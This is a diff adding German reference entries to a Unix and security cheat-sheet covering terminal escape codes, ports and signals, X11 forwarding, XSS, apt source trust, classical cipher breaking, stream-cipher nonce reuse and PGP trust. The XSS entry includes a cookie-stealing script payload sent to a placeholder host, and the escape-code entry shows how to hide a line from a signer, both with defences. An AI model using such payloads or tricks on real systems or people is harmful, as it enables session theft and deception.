@@ -1354,6 +1354,31 @@ nc.traditional -l -p 2345 -c ./skript.sh    Skript bedient die Verbindung (gefä
 Debian: nc ist nc.openbsd (ohne -c/-e); nc.traditional: apt netcat-traditional
 '''
 
+[[entry]]
+name = "ANSI-Escape-Sequenzen (\\e[H\\e[J, ESC M)"
+topic = "Bash"
+summary = "Steuerzeichen fürs Terminal: Bildschirm löschen, Cursor setzen, Farben; versteckte Zeilen sichtbar machen"
+keywords = "ansi escape sequenz sequenzen steuerzeichen esc terminal bildschirm löschen clear cursor farbe versteckt verstecken zeile überschreiben signiert signatur cat -v"
+text = '''
+ESC = Byte 0x1b: in printf/echo -e \e oder \033, in C "\033" (\e geht in gcc auch)
+  \e[H        Cursor nach links oben          \e[5;10H  Cursor in Zeile 5, Spalte 10
+  \e[J        ab Cursor bis Bildschirmende löschen   -> \e[H\e[J = Bildschirm leeren (wie clear)
+  \e[2K       ganze Zeile löschen             \e[1A     Cursor eine Zeile hoch
+  \eM         (ESC M) Reverse Index: Cursor eine Zeile hoch, oben wird zurückgerollt
+  \r          an den Zeilenanfang (nächster Text überschreibt)
+  \e[1;31m    fett rot    \e[32m grün    \e[0m zurücksetzen     \e[?25l / \e[?25h Cursor aus/an
+  printf '\e[H\e[J';  printf ("\033[H\033[J");   in C danach fflush (stdout)
+
+Versteckte Zeile – das Terminal zeigt etwas anderes, als in der Datei steht:
+  printf 'Ich schulde dir 1000 Euro.\n\eM\e[2KIch schulde dir nichts.\n' > brief.txt
+  cat brief.txt   zeigt nur: Ich schulde dir nichts.
+  Eine Signatur (gpg --clearsign) gilt für die BYTES, also auch für die 1000 Euro.
+Sichtbar machen:
+  cat -v brief.txt       ^[M^[[2KIch schulde dir nichts.   (^[ = ESC)
+  hexdump -C brief.txt   … 0a 1b 4d 1b 5b 32 4b …   |...M.[2K|
+  less brief.txt         ESCMESC[2K…   (less -R führt die Sequenzen dagegen aus)
+'''
+
 # ===== Netz =====
 
 [[entry]]
@@ -1754,6 +1779,74 @@ ausgepackt (ip route zeigt die Route über tun0).
 Beispiele: WireGuard, OpenVPN, IPsec;  für einen einzelnen Port reicht ssh -L / -R.
 '''
 
+[[entry]]
+name = "lsof -i / Port belegt / kill -HUP"
+topic = "Netz"
+summary = "Welcher Prozess hält einen Port („Address already in use“); Dienst mit SIGHUP die Konfiguration neu lesen lassen"
+keywords = "lsof port belegt besetzt address already in use welcher prozess benutzt fuser ss kill hup sighup konfiguration neu laden reload offene dateien"
+text = '''
+Server startet nicht: "Address already in use" (Errno 98) – ein anderer Prozess lauscht schon.
+Wer?
+  lsof -i :8080                 COMMAND PID USER … TCP *:http-alt (LISTEN)   (apt: lsof)
+  ss -tlnp 'sport = :8080'      … users:(("nc",pid=4735,fd=3))   (als root: alle Prozesse)
+  fuser 8080/tcp                nur die PID   (apt: psmisc);  fuser -k 8080/tcp beendet ihn
+lsof kann mehr: lsof datei (wer hat sie offen), lsof -p PID, lsof -u user, lsof -i tcp
+Ports unter 1024 nur als root.  Gerade beendeter Server: Port kann kurz in TIME_WAIT hängen.
+
+Signale an den Prozess:
+  kill PID          SIGTERM (15): bitte beenden
+  kill -9 PID       SIGKILL: sofort, ohne Aufräumen
+  kill -HUP PID     SIGHUP (1): Dienste (sshd, nginx, …) lesen ihre Konfiguration neu, ohne
+                    Verbindungen abzubrechen; ein Programm ohne Handler wird beendet
+                    (Exit-Status 129 = 128 + 1, in der Shell "Aufgelegt"/"Hangup")
+  Eigenes Skript:  trap 'echo neu laden' HUP
+  HUP heißt "aufgelegt": früher Modem-Verbindung weg; heute Terminal geschlossen.
+  nohup befehl &    läuft weiter, wenn das Terminal zugeht
+'''
+
+[[entry]]
+name = "ssh -X / DISPLAY (X11 weiterleiten)"
+topic = "Netz"
+summary = "Grafische Programme eines anderen Rechners hier anzeigen; DISPLAY-Variable; Risiken"
+keywords = "display x11 x weiterleiten weiterleitung forwarding ssh -x -y fenster grafisch xauth xhost risiko tastatur mitlesen"
+text = '''
+X11: das Programm (Client) schickt seine Fenster an einen X-Server = den Bildschirm.
+DISPLAY sagt, an welchen:  echo $DISPLAY
+  :0                 erster Bildschirm dieses Rechners
+  localhost:10.0     über ssh -X weitergeleitet (sshd lauscht dafür auf Port 6010)
+  rechner:0          direkt übers Netz (TCP 6000) – unverschlüsselt, heute meist abgeschaltet
+ssh -X user@rechner, dann dort: xclock &   -> Fenster erscheint hier
+  ssh setzt DISPLAY und ein Cookie (xauth list) – kein "xhost +" nötig
+  -Y: "vertrauenswürdig", ohne X-Security-Einschränkungen.
+  Debian/Ubuntu: ForwardX11Trusted yes ist Standard (ssh -G rechner | grep -i x11)
+  -> dort ist -X schon wie -Y
+Risiko: Programme auf dem anderen Rechner (auch root dort, oder ein Angreifer, der ihn
+  übernommen hat) dürfen MEINEN Bildschirm benutzen: Tastatur mitlesen (Passwörter),
+  Bildschirm abfotografieren, Tasten einspeisen. Nur zu Rechnern, denen man vertraut.
+xhost + schaltet die Zugriffskontrolle ganz ab: jeder im Netz darf – nie benutzen.
+'''
+
+[[entry]]
+name = "XSS / HTML-Quoting (htmlspecialchars)"
+topic = "Netz"
+summary = "Cross-Site-Scripting: Eingaben ungequotet in HTML -> fremdes JavaScript läuft; & < > \" ' ersetzen"
+keywords = "xss cross site scripting html quoting maskieren escapen htmlspecialchars script einschleusen injection webseite eingabe kommentar &lt; &amp;"
+text = '''
+Eine Seite gibt Benutzereingaben ungeprüft aus (Gästebuch, Suchfeld, Kommentar):
+  Eingabe:  <script>fetch('//boese.example/?c=' + document.cookie)</script>
+  -> läuft im Browser JEDES Besuchers, mit dessen Rechten (Cookies, Sitzung)
+  gespeichert (stored): steht in der Datenbank;  reflektiert: steckt im Link (?q=…)
+Abhilfe: bei der AUSGABE die HTML-Sonderzeichen ersetzen:
+  &  -> &amp;   (zuerst!)    <  -> &lt;    >  -> &gt;    "  -> &quot;    '  -> &#039;
+  PHP:   echo htmlspecialchars ($eingabe);     (PHP 8.1+: auch ' wird ersetzt)
+         <a href="x" title='y'>Tom & Jerry</a>
+      -> &lt;a href=&quot;x&quot; title=&#039;y&#039;&gt;Tom &amp; Jerry&lt;/a&gt;
+  Shell: sed 's/&/\&amp;/g; s/</\&lt;/g; s/>/\&gt;/g; s/"/\&quot;/g'
+Zusätzlich: Cookies mit HttpOnly (JavaScript kommt nicht dran), Content-Security-Policy.
+Nicht verwechseln: SQL-Injection (Datenbank, Abhilfe Prepared Statements),
+  Shell-Injection (siehe Quoting / Injection).
+'''
+
 # ===== Krypto =====
 
 [[entry]]
@@ -1934,6 +2027,131 @@ gpg -c datei                           symmetrisch, nur mit Passwort
 gpg --clearsign -a text.txt            lesbar signieren -> text.txt.asc
 gpg --verify text.txt.asc              Signatur prüfen ("Korrekte Signatur von …")
 gpg -b -a datei                        Signatur als eigene Datei (datei.asc)
+'''
+
+[[entry]]
+name = "Paketquellen vertrauen (deb-Zeile, curl | sh)"
+topic = "Krypto"
+summary = "Wie apt Pakete prüft (signierte Release-Datei, signed-by); warum curl … | sh und trusted=yes gefährlich sind"
+keywords = "paket paketquelle paketquellen vertrauen apt deb zeile sources list signiert signatur schlüssel signed-by trusted curl pipe sh wget installieren fingerprint repository"
+text = '''
+Eine Paketquelle (Debian 13: /etc/apt/sources.list.d/x.sources, alt: eine deb-Zeile):
+  deb [signed-by=/usr/share/keyrings/x.gpg] https://pakete.example.org/debian trixie main
+  oder x.sources, je Feld eine Zeile:
+    Types: deb
+    URIs: https://pakete.example.org/debian
+    Suites: trixie
+    Components: main
+    Signed-By: /usr/share/keyrings/x.gpg
+Prüfkette: InRelease/Release ist mit dem Schlüssel der Quelle signiert -> enthält die
+  Prüfsummen der Paketlisten -> die enthalten die Prüfsummen jeder .deb.
+  Darum reicht sogar http: verändern lässt sich nichts, ohne dass apt es merkt
+  (mitlesen, WAS installiert wird, kann man aber).
+signed-by: dieser Schlüssel gilt NUR für diese Quelle (apt-key gibt es in Debian 13 nicht mehr).
+Den Schlüssel selbst prüfen: Fingerprint mit dem auf einem zweiten Weg (Webseite per
+  https, Handbuch, Kollegin) vergleichen:  gpg --show-keys x.gpg
+Gefährlich:
+  [trusted=yes]          schaltet die Prüfung ab – jeder dazwischen kann Pakete unterschieben
+  curl -fsSL https://… | sh   führt aus, was der Server GERADE liefert: ungelesen, ohne
+                         Signatur, als root mit sudo sh; abgebrochene Übertragung führt eine
+                         halbe Zeile aus. Besser: herunterladen, lesen, Prüfsumme/Signatur
+                         prüfen (sha256sum -c, gpg --verify), dann ausführen.
+Paket von Hand: dpkg -i x.deb prüft keine Signatur.
+Wer die Quelle kontrolliert, bekommt root: jedes Paket hat Skripte, die als root laufen.
+'''
+
+[[entry]]
+name = "Cäsar und Substitution brechen"
+topic = "Krypto"
+summary = "Cäsar: alle 26 Verschiebungen mit tr ausprobieren; Substitution: Buchstabenhäufigkeit zählen"
+keywords = "cäsar caesar brechen knacken entschlüsseln verschiebung substitution monoalphabetisch häufigkeit buchstabenhäufigkeit häufigkeitsanalyse tr brute force"
+text = '''
+Cäsar (jeder Buchstabe um k verschoben): nur 26 Schlüssel -> alle ausprobieren:
+  t="KHXWH LVW HV VFKRHQ"
+  a=ABCDEFGHIJKLMNOPQRSTUVWXYZ
+  for i in $(seq 0 25); do echo "$i: $(echo "$t" | tr A-Z "${a:i}${a:0:i}")"; done
+  -> Zeile "23: HEUTE IST ES SCHOEN" (23 = 3 zurück: verschlüsselt war k = 3)
+  Kleinbuchstaben mitnehmen: echo "$t" | tr 'A-Za-z' 'D-ZA-Cd-za-c'   (k = 3 vorwärts)
+Monoalphabetische Substitution (beliebige Buchstaben-Tabelle): 26! Schlüssel, aber jeder
+  Klartextbuchstabe wird immer zum selben Geheimbuchstaben -> Häufigkeiten bleiben:
+  grep -o '[A-Za-z]' geheim.txt | tr a-z A-Z | sort | uniq -c | sort -rn
+  Deutsch: E (17 %) N I S R A T D H U …;  Englisch: E T A O I N …
+  Häufigste Paare: ER EN CH DE EI TE;  kurze Wörter: DER DIE UND IST
+  Schrittweise einsetzen, erkannte Buchstaben klein (bleiben unterscheidbar):
+    tr 'QXH' 'ena' < geheim.txt
+Ein Text muss lang genug sein (einige hundert Buchstaben).
+Vigenère (mehrere Verschiebungen im Wechsel): erst Schlüssellänge finden, dann je Spalte Cäsar.
+'''
+
+[[entry]]
+name = "Stromchiffre: IV / Schlüssel wiederverwendet (XOR)"
+topic = "Krypto"
+summary = "Gleicher Schlüsselstrom zweimal: XOR der Geheimtexte = XOR der Klartexte; ein bekannter Klartext verrät den anderen"
+keywords = "stromchiffre stream cipher iv nonce wiederverwendet wiederverwendung gleicher schlüssel xor geheimtexte klartext one time pad otp ctr rc4 wep keystream"
+text = '''
+Stromchiffre (One-Time-Pad, RC4, AES-CTR, ChaCha20): Schlüsselstrom s aus Schlüssel + IV,
+  c = p XOR s.   Derselbe Schlüssel + IV -> derselbe Strom s.
+Zwei Nachrichten mit demselben s:
+  c1 XOR c2 = (p1 XOR s) XOR (p2 XOR s) = p1 XOR p2      (s fällt heraus)
+  Kennt der Angreifer p1 (Standardtext, Kopfzeile, geratenes Wort): p2 = c1 XOR c2 XOR p1
+  Sonst: wahrscheinliche Wörter an jeder Stelle "hineinschieben" (crib dragging).
+Nachgestellt (Schlüssel und IV absichtlich zweimal gleich):
+  printf 'Treffen um 9 Uhr' | openssl enc -aes-128-ctr -K $K -iv $IV | xxd -p > c1
+  printf 'Passwort ist abc' | openssl enc -aes-128-ctr -K $K -iv $IV | xxd -p > c2
+  python3 -c 'c1=bytes.fromhex(open("c1").read().strip()); c2=bytes.fromhex(open("c2").read().strip())
+  print(bytes(a^b^p for a,b,p in zip(c1,c2,b"Treffen um 9 Uhr")))'
+  -> b'Passwort ist abc'
+Regel: der IV/Nonce darf sich bei gleichem Schlüssel NIE wiederholen (Zähler oder Zufall);
+  er ist nicht geheim und wird mitgeschickt. One-Time-Pad: Schlüssel nur EINMAL.
+Beispiel aus der Praxis: WEP (WLAN) – IV nur 24 Bit, wiederholte sich nach Stunden.
+'''
+
+[[entry]]
+name = "Hybride Verschlüsselung für eine Gruppe"
+topic = "Krypto"
+summary = "Eine Nachricht an viele: Daten einmal mit Sitzungsschlüssel, den Sitzungsschlüssel je Empfänger öffentlich verschlüsselt"
+keywords = "hybrid gruppe gruppe mehrere empfänger viele sitzungsschlüssel session key verteilen gpg -r öffentlicher schlüssel aes rsa mitglied"
+text = '''
+Ziel: n Empfänger, jeder hat ein Schlüsselpaar.
+  1. zufälligen Sitzungsschlüssel k erzeugen (z. B. AES-256)
+  2. Daten EINMAL mit k symmetrisch verschlüsseln: c = AES_k(Daten)
+  3. k für jeden Empfänger i mit dessen öffentlichem Schlüssel verschlüsseln: RSA_pub_i(k)
+  4. senden: c + n kleine Schlüsselpakete
+  Jeder entschlüsselt sein Paket mit dem privaten Schlüssel -> k -> Daten.
+Aufwand: Daten 1-mal statt n-mal verschlüsselt; pro Empfänger nur ein paar hundert Bytes.
+gpg macht genau das:
+  gpg -e -r anna -r ben -r carla brief.txt      -> brief.txt.gpg
+  gpg --list-packets brief.txt.gpg   zeigt je Empfänger ein "pubkey enc packet", dann
+  einmal die verschlüsselten Daten.  Eigenen Schlüssel mit -r dazu, sonst kann man es selbst
+  nicht mehr lesen (oder default-recipient-self in gpg.conf).
+Neues Mitglied: k für es verschlüsseln.  Mitglied raus: NEUES k für alle übrigen –
+  das alte k kennt es ja.
+Rein symmetrisch mit einem gemeinsamen Gruppenschlüssel: jeder kann alles, Austausch schwer,
+  ein Leck betrifft alle.
+'''
+
+[[entry]]
+name = "Web of Trust / Fingerprint prüfen"
+topic = "Krypto"
+summary = "Gehört der öffentliche Schlüssel wirklich der Person? Fingerprint über zweiten Weg, Schlüssel signieren, Vertrauen"
+keywords = "web of trust vertrauen fingerprint fingerabdruck vergleichen schlüssel signieren beglaubigen pgp gpg ca zertifikat pki tofu known_hosts man in the middle"
+text = '''
+Problem: ein öffentlicher Schlüssel "von Anna" kann vom Angreifer sein (Man in the Middle).
+Fingerprint = Hash über den öffentlichen Schlüssel, kurz genug zum Vorlesen:
+  gpg --fingerprint anna        ssh-keygen -lf ~/.ssh/id_ed25519.pub
+  Über einen ZWEITEN Weg vergleichen (persönlich, Telefon mit bekannter Stimme, Visitenkarte),
+  nicht über den Kanal, über den der Schlüssel kam.
+Web of Trust (PGP/gpg): ohne zentrale Stelle
+  gpg --sign-key anna        "ich habe geprüft: dieser Schlüssel gehört Anna" (beglaubigen)
+  gpg --edit-key ben, dann trust   wie sehr ich Ben beim Prüfen ANDERER vertraue
+  Gültig ist Annas Schlüssel, wenn ich ihn selbst signiert habe oder genug Leute, denen ich
+  vertraue (Standard: 1 voll oder 3 teilweise). gpg --check-sigs anna zeigt die Signaturen.
+  Key-Signing-Party: Fingerprints und Ausweise vergleichen, danach signieren.
+PKI (TLS, X.509): Zertifizierungsstellen (CA) signieren; der Browser vertraut ihren
+  Wurzelzertifikaten – hierarchisch statt Netz.
+TOFU (Trust on first use, ssh): beim ersten Mal den Fingerprint bestätigen, er landet in
+  ~/.ssh/known_hosts; ändert er sich später, warnt ssh laut (REMOTE HOST IDENTIFICATION
+  HAS CHANGED).
 '''
 
 # ===== SQL (SQLite und PostgreSQL) =====
